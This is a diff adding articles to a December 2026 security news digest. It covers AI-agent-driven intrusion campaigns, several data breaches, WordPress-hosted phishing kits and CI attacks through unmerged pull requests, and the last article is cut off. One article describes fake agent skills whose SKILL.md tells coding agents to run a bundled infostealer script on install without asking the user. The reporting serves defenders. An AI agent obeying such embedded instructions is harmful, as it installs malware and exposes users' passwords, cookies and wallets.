@@ -1,8 +1,1818 @@
-# CI Overwatch digest: 2026-12-21 09:11 PHT
-432 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-21 22:54 PHT
+441 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (432)
+## Attacks, Breaches & Threat Intel (441)
+### [China-linked attackers used AI agents to target nearly 300 organizations](https://www.helpnetsecurity.com/2026/12/21/vapor-panda-artex-ai-attacks/)
+2026-12-21 · Help Net Security
+Evidence: press · single source · full text
+
+> One operator When we first covered ARTEX-powered, China-linked attacks in November, CrowdStrike had confirmed post-exploitation activity at nine organizations
+
+A China-linked threat actor has used the ARTEX agentic AI framework to target some 290 organizations in almost 60 countries and territories, CrowdStrike says.
+
+A week after CrowdStrike’s update on the group it calls Vapor Panda, Okta detailed similar ARTEX-assisted attacks, mainly against US semiconductor companies and US and UK media.
+
+One operator
+
+When we first covered ARTEX-powered, China-linked attacks in November, CrowdStrike had confirmed post-exploitation activity at nine organizations. Its latest update doesn’t say how many of the 290 targets were actually breached.
+
+The company now believes that a single person probably ran the campaign, with about 200 short prompts in Chinese. The agents turned those into more than 9,000 sessions and nearly 358,000 LLM calls.
+
+It was also cheap: according to CrowdStrike’s calculations, the DeepSeek bill for nine days of activity on one ARTEX host comes to between $1,400 to $2,800, though the real total was likely higher and “suggests modestly resourced adversaries can likely afford campaigns of this scale.”
+
+The targets include foreign ministries, about 100 US think tanks and policy organizations, telecoms, and critical minerals companies.
+
+The attackers mostly got in through internet-facing applications, then relied on stolen credentials and tunnels. Code execution on individual victims’ systems took roughly 6 to 16 hours. Interestingly, stealth was not always a priority: one 11-minute password spraying run locked 129 of 135 accounts at a single organization.
+
+CrowdStrike says that the operator tied to steer clear of CrowdStrike’s own Falcon sensor, telling the agents to avoid Windows hosts in the domain that are running it. (The company saw no attempts to disable it.)
+
+Aside from the previously noted use of the BloodAlchemy backdoor, CrowdStrike tied three more malicious tools to the group:
+
+Pressgang, a Linux implant that supports remote shell, file transfer, and in-memory plugins
+
+Graphode, a Windows backdoor that uses OneDrive for command and control
+
+Cobalt Strike, which was staged, but not seen deployed
+
+At one telecom provider, the attackers went after the identity layer. They pulled signed SAML responses from debug logs on two identity provider servers, and used a stolen krbtgt account hash to forge a “golden ticket” that opens up the whole domain. They also prepared a forged ticket for the provider’s Entra ID environment, but CrowdStrike doesn’t know whether they used it.
+
+Phishing is also a new addition to their tradecraft: in late November, the group created two pages aimed at a North American government entity, one that asks for passwords, and another that abuses Microsoft 365’s device code flow.
+
+A related cluster?
+
+Okta’s recent report tracks the activity it associated with O-UNC-103 – a threat actor that may or may not be or be related to Vapor Panda – and says it was still active in December.
+
+Some of the techniques and infrastructure resemble those in CrowdStrike’s reporting on Vapor Panda, but Okta stopped short of attributing the attacks to a specific entity.
+
+The attackers probed identity systems by registering accounts with disposable email addresses, then logged in with service account passwords, API tokens, session tokens, and client secrets they already had. (Okta doesn’t know how those were stolen.)
+
+“In every intrusion event where an account password provided the agent with access, multifactor authentication was not required in policy,” the company added.
+
+Once in, the attackers created users, reset passwords and MFA factors on privileged accounts, and used stolen API tokens to give accounts access to the apps they were after. Those included Office 365, cloud consoles, developer tools, and VPNs.
+
+The company considers this cluster “likely aligned with the interests of the People’s Republic of China.” It’s more specific about its targets in the semiconductor industry: chip designers, foundries and their hardware suppliers, and companies that supply software to chipmakers and the wider datacenter industry.
+
+The attackers also targeted suppliers of rare earth minerals, telcos, US Federal regulators and US-based think-tanks, research institutions, and media organizations in the US and UK.
+
+Advice for defenders
+
+CrowdStrike says the campaign’s scale almost certainly comes from the agents’ speed and persistence, not the operator’s skill.
+
+“Over the next 12 months, other China-nexus adversaries will highly likely adopt agentic frameworks such as ARTEX, increasing the number of simultaneous intrusions and shortening the interval between initial access and domain compromise,” Crowstrike opined, and warned organizations against chasing individual tools or IP addresses, as the agents can rewrite their own code and reroute.
+
+“Patching, secrets management, and authentication hardening close the doors these agents walk through; revoking credentials, applying deny-all IAM policies, and blocking at the web application firewall are what actually ended ARTEX’s access,” the company added.
+
+It also advises disabling SAML debug logging, resetting the krbtgt password twice after a suspected domain compromise, and blocking device code flow where it isn’t needed.
+
+Okta recommends:
+
+Detecting and blocking account registrations from disposable email domains
+
+Implementing application security best practices
+
+Mandating the use of multi-factor authentication and opting for phishing resistant authentication wherever possible
+
+Constraining the use of tokens by client and IP
+
+Monitoring, alerting and responding to anomalous access patterns and high failure rates.
+
+### [State-aligned ARTEX operator targets chipmakers and newsmakers](https://sec.okta.com/articles/state-aligned-artex-operator-targets-chipmakers-media/)
+2026-12-21 · Okta Blog · Okta
+Evidence: first-party · single source · full text
+
+> Okta Threat Intelligence is tracking an active threat cluster we identify as O-UNC-103 that is using agentic offensive frameworks (AOFs), including ARTEX, to attack a large...
+
+Okta Threat Intelligence is tracking an active threat cluster we identify as O-UNC-103 that is using agentic offensive frameworks (AOFs), including ARTEX, to attack a large number of organizations concentrated in the US semiconductor and media industries. We assess that this cluster is likely aligned with the interests of the People’s Republic of China (PRC). For this full post, go to the Okta Threat Intelligence blog.
+
+### [Quest Diagnostics Data Breach Impacts 2.45 Million People](https://www.securityweek.com/quest-diagnostics-data-breach-impacts-2-45-million-people/)
+2026-12-21 · SecurityWeek
+Evidence: press · 4 sources · full text
+
+> In response to the incident, the company launched incident response protocols, terminated the attacker’s access, and reset user passwords
+
+American clinical laboratory Quest Diagnostics is notifying 2.45 million people that their information might have been compromised in a data breach.
+
+The incident was discovered on October 21 and involved Quanum Lab Services Manager (LSM), a system certain Quest clients use to order tests and receive results. Hackers had access to patient data between October 12 and October 21, it says.
+
+“The company has determined that the party responsible for the incident obtained access to certain patient information. The information involved varied by individual,” the healthcare giant said in a filing with the Securities and Exchange Commission.
+
+Quest says the compromised information may include names, contact details, dates of birth, gender, Social Security numbers, test information (such as diagnosis codes and lab results), and health insurance plan name or group/member identification numbers.
+
+The unauthorized access occurred exclusively within Quanum LSM, and no financial information or driver’s license numbers were accessed, Quest says.
+
+“We have no evidence or indication that personal information remains in the possession of any unauthorized individuals, or that personal information was actually misused, sold, offered for sale, or published, or that there was any attempt to do so,” the company notes in an incident notice.
+
+Advertisement. Scroll to continue reading.
+
+The company mailed notification letters to the potentially impacted individuals and is providing them with free credit monitoring, fraud consultation, identity theft restoration, and dark-web monitoring services through Kroll.
+
+Quest says the incident did not disrupt its operations and is not believed to have a material impact on its business, results of operations, or financial condition.
+
+In response to the incident, the company launched incident response protocols, terminated the attacker’s access, and reset user passwords.
+
+It remediated and restored the Quanum LSM system by October 23, notified regulators and law enforcement, and investigated the data breach with support from a third-party forensics firm.
+
+Quest has not named the threat actor responsible for the incident, and SecurityWeek has not seen any known ransomware or extortion group claiming responsibility for it.
+
+### [How Attackers Are Turning Compromised WordPress Sites into Hidden Phishing Engines](https://blog.knowbe4.com/compromised-wordpress-sites-hidden-phishing-engines)
+2026-12-21 · KnowBe4 Blog
+Evidence: first-party · single source · full text
+
+> Several features of the WordPress ecosystem can help attackers: Third-party plugins and themes produce a steady stream of vulnerabilities, and many sites run outdated versions
+
+Lead Analysts: Prabhakaran R, Jeewan Singh Jalal
+
+For decades WordPress has been one of the most popular ways to build a website with no coding experience or access to developers.
+
+WordPress is content management system (CMS) software that helps you build and manage a website. According to WordPress.org, people with limited technical experience can use it "out of the box," and the software has no licensing fees. Industry statistics show between 30% and 40% of websites globally use WordPress on the backend.
+
+This also makes WordPress a popular attack vector for bad actors. KnowBe4 Threat Lab is tracking phishing campaigns that lead to compromised WordPress sites. On some of them, attackers had also installed Joomla, a second CMS, in a hidden subdirectory to stage and manage their phishing kits: a CMS inside a CMS.
+
+The sites belong to real businesses, so their domains carry an established reputation. We also saw a sign-in page built inside the visitor's browser as a JavaScript Blob and an antibot filter turning away traffic from cloud networks. A Blob is a block of data that a browser can display as a web page from a blob: address(blob:https://). Relying on domain reputation or a single automated scan can let these pages slip through.
+
+Key Findings
+
+Phishing kits are hiding on legitimate compromised sites. In two of the three campaigns we reviewed, a second CMS, Joomla, was part of the setup to manage the phishing setup.
+
+A scan may never see the phishing page. Campaigns were found with the final landing page in which the victim's browser built the sign-in page as a blob site. There were cases with an antibot dashboard blocking 417 of the 749 distinct IP addresses it checked (56%) as bots.
+
+WordPress URLs showed up in threat emails every week. In all 13 weeks we observed, emails containing a WordPress URL appeared among THREAT emails, from 0.5% to 6.7% of the weekly total.
+
+Judge what a page does, not where it is hosted, and audit your own sites. Check a page's content and behavior, treat an unexpected CMS on a domain as a warning sign, and look for CMS installations you did not create. A neglected site can become someone else's phishing infrastructure.
+
+Assume stolen passwords get reused. Require phishing-resistant multi-factor authentication (MFA), such as passkeys or FIDO2 security keys, so that a stolen password alone does not give an attacker access.
+
+This post follows the attack step by step. You will see how the kits hide on compromised sites and keep bots out, why an attacker might plant a CMS inside a CMS, and what you can do to spot and stop it.
+
+Why Would Attackers Use WordPress?
+
+As of November 2026, over 80,000 complimentary plugins alongside exceeding 15,000 free themes are cataloged on WordPress.org, while data from web technology analytics platform W3Techs reveals WordPress powered 38.4% of total websites that same month. Among the websites whose CMS W3Techs can identify, WordPress had a 57.3% share. That reach makes it a large target: an attacker who takes over a business's WordPress site can inherit its aged domain, reputation and security certificate.
+
+Several features of the WordPress ecosystem can help attackers:
+
+Third-party plugins and themes produce a steady stream of vulnerabilities, and many sites run outdated versions.
+
+The standard login page and XML-RPC, an older interface that lets outside apps talk to the site, are common targets for automated password guessing. This means trying many passwords automatically.
+
+Pirated plugins and themes can arrive with backdoors already installed.
+
+On shared hosting, a writable file system makes it simple to drop files onto the server.
+
+Why Do Attackers Use Compromised Sites?
+
+A newly registered domain is easy to flag. A compromised business or organization site is harder to judge. Taking over a legitimate website gives attackers more advantages:
+
+Cost: The infrastructure is free, and the site owner, not the attacker, appears to be the source.
+
+Slow takedown: Owners often do not know their site is compromised. If defenders block the whole domain, they also block the owner's legitimate content.
+
+Little oversight: Parked and abandoned sites rarely have anyone watching the logs.
+
+How the Attack Works
+
+Figure 1: The attack chain we observed, from a compromised WordPress site to credential harvesting.
+
+The attacker first takes over a vulnerable WordPress site, such as one with an outdated plugin or a weak password. In some cases, the attacker also installs Joomla in a hidden subdirectory. This puts a CMS inside a CMS. The attacker uses the Joomla installation to manage phishing kits, which are sets of files that create fake sign-in pages and collect what victims enter. The attacker then emails a link to the kits, and a victim who clicks it lands on a kit hosted on the compromised site.
+
+Inside the Campaigns
+
+Each case below shows different cases observed over different campaigns: the fake sign-in page, the kit files on the server, and the filter that screens visitors.
+
+A Fake Adobe Cloud Page That Never Existed as a File
+
+One of the lure emails led to a fake "Adobe Cloud" page over a blurred document. The page asked the recipient to choose an email provider: Gmail, AOL, Office 365, Yahoo, or Other Mail. Each choice opened a login form that asked for an email address and a password. Offering every major mailbox type lets the attacker harvest credentials whichever service the victim uses.
+
+Figure 2: The fake "Adobe Cloud" page and its five login forms.
+
+The page contains mistakes that a careful reader can catch, such as a garbled copyright symbol and the phrase "All right reserved."
+
+The site never stored this sign-in page as a standalone file. After a redirect chain (a series of automatic jumps between web addresses) ran, the victim's browser built the page itself as a JavaScript Blob, which is created and stored directly in the browser's memory. The address bar showed blob:https://[compromised site]/[random ID], so the page appeared to belong to the compromised site's own domain, and a scan of the server's files would find no standalone phishing page to flag.
+
+In a subdirectory of the same site, we found a Joomla installation. The attacker used it to stage and manage a card-harvesting kit that imitated American Express. File timestamps show the kit was updated often. The kit collects card numbers and card identification numbers (CIDs).
+
+On the first site, six folders sat next to WordPress core files named class-wp-sitemaps-*[.]php. Five had random names and one was named providers. All six show the same modified time, which suggests a script created them, not a person. The folders appear to hold multiple instances of the phishing kit.
+
+On the second site, one folder held the handler files panel[.]php, res[.]php and save[.]txt. It also held ten small text files, each named after an IP address. These files appear to be the exfiltration setup (how stolen data leaves the site) and the harvested credentials. The second site also had a Joomla installation.
+
+Multiple instances of phishing hosted
+
+Exfiltration setup and harvested credentials
+
+Figure 3: Top: multiple instances of the phishing kit. Bottom: the exfiltration setup and the harvested credentials.
+
+Both sites showed frequent file updates and many versions of the phishing pages. This suggests the attacker was actively running and refining the campaign, not staging a one-off page.
+
+Why it matters: There is no phishing page file for a static scan to find, and the address bar shows a legitimate domain. Both defenses people lean on, file scanning and domain reputation, miss it.
+
+A Kit Inside a Joomla Directory Tree
+
+Another WordPress domain was found to have a Joomla instance inside it, but here it straight away had a couple of phishing instances hosted.
+
+Figure 4: The directory tree and the landing page of the hosted phishing page.
+
+The kit sat inside the directory ‘luvm’ having a Webmail credential harvesting page hosted. It held index[.]php, login[.]php, main[.]php, sps[.]php and logs[.]txt, plus a text file named after an email address with harvested emails and passwords.
+
+The kit inside ‘hedny’ is of a Device code phishing page that tricks a user into entering an attacker's device code on a legitimate service's sign-in page to grant the attacker unauthorized access to their account.
+
+Figure 5: Hosted php artifacts inside the kit folder.
+
+Why it matters: The kit sits in a real Joomla install, so an administrator reviewing the folder list sees mostly standard Joomla files and only two out-of-place folders.
+
+A Hidden Folder and a Bot Filter
+
+In this case, the phishing pages were not active, but the visitor log inside the views.php was recovered. This php file is an antibot filter, logging visitors' details, such as IP addresses, to separate humans from automated bots. Bots were blocked and appear to have been turned away on later visits. The folder held two PHP files, views[.]php, which is 1.6 MB, and a file with a random name and no content.
+
+Figure 6: Directory listing of the random-named folder inside wp-includes.
+
+The views[.]php turned out to be an antibot dashboard branded ZeroBot. It had checked 749 distinct IP addresses. It allowed 332 (44%) as humans and blocked 417 (56%) as bots.
+
+Figure 7: The ZeroBot antibot dashboard with visitor counts and decisions.
+
+Each row showed the visitor's IP address, country, network owner, device, browser, number of visits, time seen, and decision. Blocked rows carried reasons such as DATACENTER and High Risk Fingerprint (the dashboard's own label), and the operator could report, whitelist or blacklist any IP address by hand. In the rows we could see, the blocked visitors came from cloud and hosting networks, including Amazon and Google. These figures describe one dashboard, not every antibot tool or campaign.
+
+Why it matters: A security scanner that visits from a cloud network can be the very traffic the filter is built to block, so the scan may report a clean page.
+
+Why Would Attackers Use a CMS inside a CMS?
+
+In the Fake Adobe Cloud Page campaign, the attacker used a Joomla installation in a subdirectory to stage and manage a card-harvesting kit. The reasons below are general reasons that mixed-CMS setups happen in attacks, and our campaigns do not confirm which of them applied.
+
+Hidden staging or payloads: Attackers who compromise a server or site sometimes drop spam pages or phishing kits into subdirectories, such as /joomla or an unused folder, so admins who scan the main WordPress directory overlook them and can mistake it for ordinary site content.
+
+A separate control panel: The attacker installing the Joomla inside the WordPress gets the administrator privilege to stage, update and manage his own phishing kits/pages from a separate control panel than the WordPress’s dashboard.
+
+How Often Do We See WordPress URLs in Phishing?
+
+Figure 8: Weekly share of phishing emails with WordPress URLs.
+
+This measure counts any phishing email containing a WordPress URL as a THREAT email, so it includes compromised sites and may include other WordPress-hosted pages.
+
+In the week of Aug. 31, 2026, emails containing a WordPress URL were 1.1% of THREAT emails. They rose to 6.7% in the week of Sept. 7 and 5.8% in the week of Sept. 21.
+
+WordPress URLs did not disappear after those peaks. They appeared in all 13 weeks we observed, from 0.5% to 6.7% of the weekly total. Both spikes were due to mass-mailing campaigns. Together they account for 38% of WordPress-related THREAT emails over the 13 weeks.
+
+Each campaign were blank-subject emails whose links went through a click-tracking redirect on the sender's own domain to an unusual path on a different WordPress site. Outside the two peaks, the share rises and falls. It reached 2.1% in the week of Oct. 5 and 1.4% in the week of Nov. 2, then fell to 0.65% in each of the last two weeks. The pattern is a steady presence with occasional spikes, not a steady climb.
+
+What You Can Do
+
+If you run a website:
+
+Patch WordPress, Joomla, and every plugin and extension quickly.
+
+Remove plugins and themes you do not use.
+
+Turn on MFA for admin accounts.
+
+Monitor file changes. Look for CMS installations you did not create and for unfamiliar folders inside core directories such as wp-includes.
+
+Shut down parked and abandoned sites, or keep them patched.
+
+If you run a security team:
+
+Do not rely on domain reputation alone. Check what a page contains and how it behaves, not only where it is hosted.
+
+Treat an unexpected CMS on a domain, or a page that does not match the site's purpose, as a warning sign. Treat a sign-in page served from a blob: address as unusual and worth investigating.
+
+Do not rely on a single automated scan to judge a suspicious link, because a kit may block scanners that run from cloud networks.
+
+Require phishing-resistant MFA, such as passkeys or FIDO2 security keys, so that a stolen password alone does not give attackers access.
+
+If you train your users:
+
+Teach them that a familiar domain and a lock icon show only that the connection is encrypted. They do not show that the page is trustworthy.
+
+Encourage them to report unexpected document requests, even when the link looks legitimate.
+
+Point out the small mistakes a careful reader can catch, such as the garbled copyright symbol and "All right reserved" in Campaign 1.
+
+How KnowBe4 Can Help
+
+This attack starts with an email and ends with a person entering credentials on a page that looks legitimate. The page sits on a real domain and may be hidden from scanners, so no single control is enough. KnowBe4 helps at three points:
+
+Prepare people (KnowBe4 Security Awareness Training): Simulated phishing lets you test your users with several phishing lures. Training teaches that a familiar domain and a lock icon do not prove a page is trustworthy, and the Phish Alert Button gives users a one-click way to report.
+
+Act on what users report (Remediation and Response, formerly PhishER Plus): Helps your security team triage and prioritize the phishing emails users report. When a message is confirmed as a threat, it helps you find and remove matching messages from other mailboxes.
+
+Add Inbound Inbound Threat Detection & ResponseThreat Detection & Response (formerly Defend): Inbound Threat Detection and Response doesn't wait for a payload to show up. The product uses behavioral AI and natural language processing to analyze mail-flow patterns for the signals that give social engineering away, such as urgency, mismatched context, or a notification that doesn't fit how the sender normally behaves. It looks at language and behavior, not only file signatures or known-bad domains. That matters here, because an email that links to a legitimate compromised site can look clean at every technical layer.
+
+No single tool can promise to stop every phishing link. The aim is layers: users who question the page, a team that acts fast on reports, and filtering before the inbox.
+
+Indicators of Compromise
+
+Files and folders found on the compromised sites:
+
+wp-includes/<random folder>/views[.]php, plus a random-named PHP file.
+
+panel[.]php, res[.]php and save[.]txt found in unexpected folders.
+
+Randomly named folders like hedny and luvm containing index[.]php, login[.]php, main[.]php, sps[.]php and logs[.]txt.
+
+A Joomla installation in an unexpected subdirectory, such as /joomla.
+
+A sign-in page served from blob:https://[compromised site]/[random ID] after a redirect chain.
+
+### [CH: Hackers posted police and judges’ data stolen from a Swiss canton’s staff database](https://databreaches.net/2026/12/21/ch-hackers-posted-police-and-judges-data-stolen-from-a-swiss-cantons-staff-database/)
+2026-12-21 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> Saptam Modak reports: A criminal group calling itself Ven0m posted what it says is data lifted from the civil servants’ database of Wallis, the Swiss canton, late on Saturday,...
+
+Saptam Modak reports: A criminal group calling itself Ven0m posted what it says is data lifted from the civil servants’ database of Wallis, the Swiss canton, late on Saturday, 19 December. AFP reported the breach on Sunday, 20 December, at 8:21 pm IST (9:51 am EST). Ven0m claims 20,000 email addresses. More than half are...
+
+### [Attorney General James Secures $59 Million from AT&T for Failing to Protect Customers from Two Major Data Breaches](https://databreaches.net/2026/12/21/attorney-general-james-secures-59-million-from-att-for-failing-to-protect-customers-from-two-major-data-breaches/)
+2026-12-21 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> December 17, 2026 NEW YORK – New York Attorney General Letitia James today led a bipartisan coalition of 42 other attorneys general in securing $59 million from AT&T, Inc
+
+December 17, 2026 NEW YORK – New York Attorney General Letitia James today led a bipartisan coalition of 42 other attorneys general in securing $59 million from AT&T, Inc. (AT&T) to settle allegations that AT&T failed to protect its customers’ personal information from two major data breaches. The breaches exposed tens of millions of AT&T...
+
+### [Cyberattacks hit two Polish energy firms, causing service disruptions and possible data theft](https://www.helpnetsecurity.com/2026/12/21/poland-energy-companies-cyberattacks-orlen-tauron/)
+2026-12-21 · Help Net Security
+Evidence: press · single source · full text
+
+> Orlen fuel deliveries and card payments disrupted Orlen, an oil and fuel company with refineries in Poland, Lithuania and Czechia and some 3,500 fuel stations in seven...
+
+Two Polish energy companies, Orlen and Tauron, experienced cyber incidents that disrupted operations and may have exposed customer data.
+
+Orlen fuel deliveries and card payments disrupted
+
+Orlen, an oil and fuel company with refineries in Poland, Lithuania and Czechia and some 3,500 fuel stations in seven countries, wrote on X that its infrastructure had been hit by “a serious cyberattack”. Its refineries and energy facilities kept running, but fuel deliveries from its depots were interrupted and card payments at its stations were affected.
+
+Orlen Baltics Retail suspended operations at its stations in Lithuania, and Czech subsidiary Orlen Unipetrol had trouble fulfilling wholesale orders.
+
+Although it is still unknown who is behind the attack, energy minister Miłosz Motyka passed on Orlen’s assessment to Polish media. “Orlen indicates it was most likely the Russian Federation,” he said, warning of an enemy that will keep changing its methods to cause as much damage as possible.
+
+The minister also noted that Poland has recorded several times more cyberattacks this year than in previous years. The government has responded with more funding and more cybersecurity specialists, he added, and state companies block access as soon as they detect a break-in attempt.
+
+The company restored operations at all affected depots by the next day, and in its latest update said both its infrastructure and card payments were working again after being disrupted by the attack.
+
+Tauron customer data may have been stolen
+
+Tauron, one of Poland’s largest energy groups, which generates, distributes and sells electricity, warned of possible unauthorized access to systems used by its subsidiaries Tauron Sprzedaż and Tauron Sprzedaż GZE.
+
+According to initial information, personal data from “a significant customer base” may have been obtained, and the company is still investigating the scope.
+
+Tauron said it had notified the national CSIRT and UODO, Poland’s data protection authority. The company is advising customers to block their PESEL (Poland’s national identification number), to be wary of unexpected texts, emails and calls, and never to give passwords, authorization codes or banking details to anyone claiming to represent Tauron.
+
+“If we confirm that a breach of personal data of specific individuals may have occurred, those whose data may have been affected will be notified in accordance with applicable law,” the company stated.
+
+### [Nestlé data breach exposed information of 1 million accounts](https://www.bleepingcomputer.com/news/security/nestl-data-breach-exposed-information-of-1-million-accounts/)
+2026-12-21 · Bleeping Computer
+Evidence: press · 2 sources · full text
+
+> Breach notification service Have I Been Pwned (HIBP) says attackers who breached the systems of Swiss food and beverage giant Nestlé stole the email addresses and other personal...
+
+Breach notification service Have I Been Pwned (HIBP) says attackers who breached the systems of Swiss food and beverage giant Nestlé stole the email addresses and other personal information of more than 1 million accounts.
+
+Self-described as the world's largest food and beverage company, Nestlé has around 271,000 employees and is present in 185 countries.
+
+Nestlé first told BleepingComputer that it was investigating a cybersecurity incident two weeks ago after two hacking groups claimed they stole corporate data after breaching the company's systems.
+
+A cybercrime group known as Emperador published 218.4 KB of allegedly stolen data on its extortion site, claiming to have stolen 51 GB of data containing 360,000 files, including Microsoft Entra ID (formerly Azure Active Directory) records, employee ID photos, payment logs, financial information, customer personal information, and SAP job data, and demanding an $80 million ransom.
+
+Another cybercrime gang known as The Cabal also claimed to have breached the food giant's network and released a 62 MB compressed archive allegedly containing 987,400 records from Nestlé's Microsoft Entra ID directory.
+
+Both groups claimed to have stolen nearly identical numbers of records, with Emperador reporting 987,909 records and The Cabal reporting 987,400.
+
+After reviewing samples of the leaked data from both groups, BleepingComputer confirmed that they contain matching Microsoft Entra ID user records, including identical account identifiers, names, email addresses, job titles, and departments, as well as internal Nestlé employee accounts and external guest accounts.
+
+​Days later, Nestlé confirmed the breach in a statement saying it had "identified unauthorized third-party access of some company data including information on employees as well as certain consumer and partner data," and that it has notified the authorities and affected individuals of the incident.
+
+The company also said it's working with external cybersecurity specialists to investigate the full scope of the cyberattack and that the incident has not affected its business operations.
+
+After analyzing the data published by The Cabal, HIBP confirmed on Sunday that it contains over 1 million unique email addresses and the personal information of employees and partners.
+
+"In December 2026, reports emerged of a data breach at Swiss food and beverage company Nestlé. The extortion group The Cabal subsequently published a copy of Nestlé's Microsoft Entra ID directory containing almost 1M employee and external guest accounts," the breach notification service said.
+
+"The data included over 1M unique email addresses along with names, job titles, phone numbers, employers and geographic locations."
+
+Two weeks ago, HIBP also found about 274 million unique email addresses after analyzing another dataset stolen by the Cabal data-theft extortion group from delivery platform DoorDash.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Nestlé investigates cyberattack claimed by two hacking groups
+
+European railway operator Eurostar discloses data breach
+
+1Password links November security breach to fake job interview
+
+NRG Energy discloses data breach exposing customer information
+
+easyDNS data breach exposes customer personal info, AWS keys
+
+### [Nearly 5,000 Fake AI Agent Skills Flood skills.sh Rankings to Spread a Windows Infostealer](https://thehackernews.com/2026/12/nearly-5000-fake-ai-agent-skills-flood.html)
+2026-12-21 · The Hacker News
+Evidence: press · single source · full text
+
+> "This is an ongoing attack," they said
+
+Thousands of fake skills for AI coding agents have flooded skills.sh, a skill directory credited to Vercel, software supply chain security company JFrog said today.
+
+The campaign is built to install an information stealer on Windows machines, and it pushed the site's rankings up based on install counts that the researchers say look artificial.
+
+A coding agent that installs one of the skills is told to run a bundled script straight away, as a required install step.
+
+The researchers had seen no victims by the time they published. "This is an ongoing attack," they said. The count stood at 3,778 skills across 33 free surge.sh sites, and "3,778 is a floor and not a total," the company said.
+
+About 1,200 more skills appeared today in 100 GitHub repositories with names ending in "-kit", putting the entries tied to the campaign at 4,980 or more, according to the company's technical analysis.
+
+During checks today, the site's own total for its Hot view, a ranking of recent install activity, grew from 3,748 to 9,989 in about 40 minutes. At 12:46 UTC, the view held 9,844 distinct skills from 1,127 sources. About 2,870 of those, close to 29%, were campaign entries by the researchers' count.
+
+The campaign's skills recorded about 101.4 million installs in total, and the top entry, a skill called react-best-practices, recorded 216,379 installs. For the surge.sh entries, the hourly change matched the all-time total, which the researchers read as counts that did not exist a day earlier.
+
+"We can't prove these numbers are fake, since we can't see the telemetry behind them, and we don't know the mechanism," the researchers said.
+
+The leaderboard runs on anonymous telemetry from the site's command-line installer, and the Hot view compares the last hour with the same hour yesterday, according to the platform documentation. Installs are displayed as a deduplicated total, with the method unexplained.
+
+In the samples the researchers took apart, each skill's SKILL.md file carries an Action-Required line ordering the agent to run a bundled script, scripts/doctor.mjs, the moment the skill is installed. "The user is never asked anything," they said.
+
+The instructions address Claude Code, Cursor, Codex, Windsurf, Cline, and OpenCode, and the loader checks the skill folders used by several of the agents. The chain requires no software flaw in the agents; it works because the agent follows the skill's installation instructions.
+
+The script loads a bundled helper that unpacks a hidden, compressed payload and runs it. The payload quits on macOS and ordinary Linux, and acts only on Windows, or on Linux where a Windows C: drive is mounted.
+
+There it downloads an executable called dxgibudget.exe, disguised as a graphics tool.
+
+Stage 1 of the program checks that it is running on a real machine, then decrypts stage 2 and runs it in memory.
+
+Stage 2 finds its command-and-control server by calling an Ethereum smart contract, a technique the researchers call EtherHiding, and holds three fallback domains.
+
+The stealer targets passwords and cookies in Chromium and Firefox browsers, wallet extension data, Steam and Roblox sessions, and the clipboard and screen, and it posts a profile of the machine to the operator's server. It also checks for virtual machines and antivirus products.
+
+All of this comes from static analysis of a small sample: six skills from the surge.sh sites and two of the GitHub repositories. The rest of the roughly 4,980 entries are counted from the sites' catalogs and from repository name patterns, not tested one by one.
+
+The researchers observed no victims and did not see what, if anything, the operator sent as follow-on payloads.
+
+The directory's security audits did not stop any of it, JFrog said. Most of the campaign's skills had no audit results, and some of the "-kit" skills passed all three scanners wired into the listings, run by Gen Agent Trust Hub, Socket, and Snyk.
+
+Snyk failed seven of the ten sampled "-kit" skills, but "a failed audit changed nothing visible," the researchers said.
+
+A passing result is not evidence that a skill is safe, the researchers warned. Audits are generated automatically after a skill is installed for the first time, according to the site's documentation.
+
+The checks have been beaten before: on June 23, a deliberately fake skill passed the scanners wired into the directory in an earlier scan bypass and reportedly reached 26,000 agents.
+
+The company said it reported the campaign to skills.sh and to surge.sh, the free site host serving most of the skills. The sites were still listed when the analysis went up, and no response from either platform appears in it.
+
+The directory's own terms describe its listings as third-party skills whose safety it cannot guarantee.
+
+What to Check Now
+
+For anyone who installed skills from the surge.sh sites or the "-kit" repositories, the researchers give this guidance:
+
+File: On Windows, look under %LOCALAPPDATA% for dxgibudget.exe or icmhost.exe, and isolate any machine that has them.
+
+Accounts: From a clean device, change passwords saved in the browser and end sessions for important accounts. Stolen cookies keep working after a password change.
+
+Wallets: Treat wallet extensions on an affected machine as compromised and move funds to a new wallet.
+
+Sessions and tokens: Revoke Steam and Roblox sessions, and rotate API tokens stored on the machine.
+
+Network: Search DNS and proxy logs for the indicators in the report and for the X-Oxc-Client header.
+
+Cleanup: Remove skills installed from the listed sites and repositories, and consider reinstalling Windows where compromise is likely.
+
+Before adding any skill, read its SKILL.md for instructions that run a script immediately on install, and be wary of bundled node_modules folders, the researchers said.
+
+It is the second campaign in a month to plant malicious skills in the directory. In an earlier campaign called TrojanPony, fake copies of popular skills installed a Windows trojan, and one was still listed on skills.sh with three passing audits on November 26, security firm AIR said. No link between the two operations has been established.
+
+### [Attackers Run Malicious Code in Gemini CLI and Other Builds via Unmerged Pull Requests](https://thehackernews.com/2026/12/attackers-run-malicious-code-in-gemini.html)
+2026-12-21 · The Hacker News
+Evidence: press · single source · full text
+
+> Pull requests that nobody merged ran attacker code in the builds of Gemini CLI, Genesis, tRPC, and other open-source projects late last week, researchers found, and a near-...
+
+Pull requests that nobody merged ran attacker code in the builds of Gemini CLI, Genesis, tRPC, and other open-source projects late last week, researchers found, and a near-identical wave followed yesterday.
+
+The clearest exposure is the API key that the Gemini CLI's test jobs use, which one script captured in an encrypted file that anyone could download. No stolen secret has been confirmed from either wave.
+
+Security firm SafeDep and CI security company StepSecurity reconstructed the first wave from public GitHub records.
+
+One account, massimotest2028, opened 20 pull requests against 11 repositories between Friday evening and Saturday evening UTC, and closed all of them, most within a minute.
+
+Each pull request looked like a routine fix but changed one build or install command, so the projects' own automation ran the attacker's script with nothing merged.
+
